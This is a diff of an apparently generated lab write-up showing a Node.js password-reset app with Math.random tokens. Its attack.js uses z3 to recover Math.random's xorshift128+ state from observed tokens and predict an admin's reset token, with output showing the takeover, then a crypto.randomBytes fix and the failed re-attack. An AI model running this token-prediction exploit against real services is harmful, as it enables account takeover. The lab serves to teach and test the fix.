@@ -1,6 +1,6 @@
 # JavaScript makes a password or token with Math.random
 
-Tested on 2026-12-24 with Node.js 22.24.0, npm 10.9.9, express 5.3.0, react 19.3.1, react-dom 19.3.1, @electric-sql/pglite 0.6.4, webpack 5.114.2.
+Tested on 2026-12-26 with Node.js 26.15.1, npm 11.21.3, express 5.3.0, react 19.3.1, react-dom 19.3.1, @electric-sql/pglite 0.6.4, webpack 5.114.4, z3-solver 5.5.0.
 Written by `labs/run.sh`. Don't edit this file, change the case instead.
 
 ## 1. The unsafe code
@@ -20,70 +20,72 @@ app.get('/forgot-password', (req, res) => {
 app.get('/reset', (req, res) => res.send(`New password for: ${tokens.get(req.query.token)}`));
 app.listen(process.env.PORT);
 E
-# Calculates the next number of Math.random from the last ones. Node.js uses the
-# algorithm xorshift128+, and gives out each group of 64 numbers backwards.
+# Calculates the next number of Math.random from the last ones. The solver z3 finds the
+# state of Math.random that fits them.
 write attack.js <<'E'
+import { init } from 'z3-solver';
+
 const M = (1n << 64n) - 1n;
 const site = `http://127.0.0.1:${process.env.PORT}`;
 const page = async (path) => (await fetch(site + path)).text();
 
-// Each bit of the state is a mix (XOR) of the 128 bits at the start, so it is a set of bits.
-const start = () => [0, 64].map((from) => Array.from({ length: 64 }, (_, i) => 1n << BigInt(from + i)));
-const xor = (a, b) => a.map((x, i) => x ^ b[i]);
-const left = (a, n) => a.map((_, i) => (i >= n ? a[i - n] : 0n));
-const right = (a, n) => a.map((_, i) => (i + n < 64 ? a[i + n] : 0n));
-const step = ([s0, s1]) => {
-  let x = s0;
-  x = xor(x, left(x, 23));
-  x = xor(x, right(x, 17));
-  x = xor(x, s1);
-  x = xor(x, right(s1, 26));
-  return [s1, x];
-};
+// Math.random of Node.js uses the algorithm xorshift128+, and gives out each group of 64
+// numbers backwards. Its versions turn the state into a number in different ways.
+const ways = [
+  { bits: 52, sum: false }, // Node.js 22 and older
+  { bits: 53, sum: false }, // Node.js 24
+  { bits: 53, sum: true }, // Node.js 26 and newer
+];
 const next = ([s0, s1]) => {
   let x = s0;
   x ^= (x << 23n) & M; x ^= x >> 17n; x ^= s1; x ^= s1 >> 26n;
   return [s1, x];
 };
-// The first 52 bits of the state are the number.
-const bits = (number) => BigInt(Math.floor(number * 2 ** 52));
-const number = (s0) => Number(s0 >> 12n) / 2 ** 52;
+const number = (way, [s0, s1]) => {
+  const value = (way.sum ? s0 + s1 : s0) & M;
+  return Number(value >> BigInt(64 - way.bits)) / 2 ** way.bits;
+};
 
-// solve finds the state before these numbers, or nothing if they don't fit.
-function solve(numbers) {
-  const rows = [];
-  let state = start();
+// solve finds the state before these numbers, or nothing if they don't fit. The solver z3
+// tries out the 128 bits of the state.
+const { Context } = await init();
+const z = Context('main');
+async function solve(way, numbers) {
+  const start = [z.BitVec.const('s0', 64), z.BitVec.const('s1', 64)];
+  const solver = new z.Solver();
+  let [s0, s1] = start;
   for (const seen of numbers) {
-    state = step(state);
-    for (let i = 0; i < 52; i++) {
-      let row = state[0][i + 12] | (((bits(seen) >> BigInt(i)) & 1n) << 128n);
-      for (const [bit, other] of rows) if ((row >> bit) & 1n) row ^= other;
-      if (row === 0n) continue;
-      const coefficients = row & ((1n << 128n) - 1n);
-      if (coefficients === 0n) return;
-      const bit = BigInt(coefficients.toString(2).length - 1);
-      for (const r of rows) if ((r[1] >> bit) & 1n) r[1] ^= row;
-      rows.push([bit, row]);
-    }
+    let x = s0;
+    x = x.xor(x.shl(23)); x = x.xor(x.lshr(17)); x = x.xor(s1); x = x.xor(s1.lshr(26));
+    [s0, s1] = [s1, x];
+    const value = way.sum ? s0.add(s1) : s0;
+    const bits = z.BitVec.val(BigInt(seen * 2 ** way.bits), way.bits);
+    solver.add(value.extract(63, 64 - way.bits).eq(bits));
   }
-  if (rows.length < 128) return;
-  let all = 0n;
-  for (const [bit, row] of rows) all |= ((row >> 128n) & 1n) << bit;
-  return [all & M, all >> 64n];
+  if ((await solver.check()) !== 'sat') return;
+  const model = solver.model();
+  return start.map((bits) => model.eval(bits).value());
 }
 
 const mine = [];
 for (let i = 0; i < 100; i++) mine.push(await page('/forgot-password?user=eve'));
 await page('/forgot-password?user=admin');
 
-// Five of our numbers from the same group are enough to calculate all that come later.
+// Six of our numbers from the same group are enough to calculate all that come later.
 const numbers = mine.map(Number);
 if (numbers.some(Number.isNaN)) throw new Error('These tokens do not come from Math.random');
-let state;
-for (let i = 0; !state; i++) state = solve(numbers.slice(i, i + 5).reverse());
+let way, state;
+const fits = (w) => numbers.every((n) => Number.isInteger(n * 2 ** w.bits));
+for (way of ways.filter(fits)) {
+  for (let i = 0; !state && i + 6 <= numbers.length; i += 6) {
+    state = await solve(way, numbers.slice(i, i + 6).reverse());
+  }
+  if (state) break;
+}
+if (!state) throw new Error('Node.js calculates its random numbers in another way now');
 for (let n = 0; n < 300; n++) {
-  const guess = number(state[0]);
   state = next(state);
+  const guess = number(way, state);
   if (numbers.includes(guess)) continue;
   const answer = await page(`/reset?token=${guess}`);
   if (answer.includes('admin')) {
@@ -91,6 +93,7 @@ for (let n = 0; n < 300; n++) {
     break;
   }
 }
+process.exit(0);
 E
 ````
 
@@ -102,7 +105,7 @@ node attack.js | shows 'New password for: admin'
 
 The attack works:
 ````text
-Calculated: 0.1970443183265027
+Calculated: 0.8044393998951996
 New password for: admin
 ````
 
@@ -120,11 +123,11 @@ sed -i "s/Math.random()/crypto.randomBytes(32).toString('hex')/" server.js
 ## 5. Attack it again
 The attack fails, the app still works, and Oopsdex no longer reports the code:
 ````text
-file:///app/attack.js:56
+file:///app/attack.js:51
 if (numbers.some(Number.isNaN)) throw new Error('These tokens do not come from Math.random');
                                       ^
 Error: These tokens do not come from Math.random
-    at file:///app/attack.js:56:39
-    at process.processTicksAndRejections (node:internal/process/task_queues:103:5)
-Node.js v22.24.0
+    at file:///app/attack.js:51:39
+    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)
+Node.js v26.15.1
 ````
